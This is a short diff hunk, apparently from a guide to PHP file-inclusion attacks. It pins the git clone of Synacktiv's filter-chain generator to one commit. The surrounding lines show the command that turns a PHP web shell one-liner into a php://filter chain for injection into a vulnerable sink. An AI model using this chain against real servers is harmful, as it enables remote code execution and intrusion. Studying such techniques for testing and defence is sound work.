@@ -109,7 +109,7 @@ The modern flagship technique (Synacktiv, 2022). If you have a `php://`-capable 
 
 ```bash
 # Generate the chain (public tool, no CVE — it abuses documented iconv behaviour):
-#   git clone https://github.com/synacktiv/php_filter_chain_generator
+#   git clone https://github.com/synacktiv/php_filter_chain_generator && git -C php_filter_chain_generator checkout ce3cc76800827ad6f5a6438c69882068f3e0d71a
 python3 php_filter_chain_generator.py --chain '<?php system($_GET["c"]); ?>'
 # Tool prints a long php://filter|convert.iconv.*|...|resource=php://temp string.
 # Drop it into the sink:
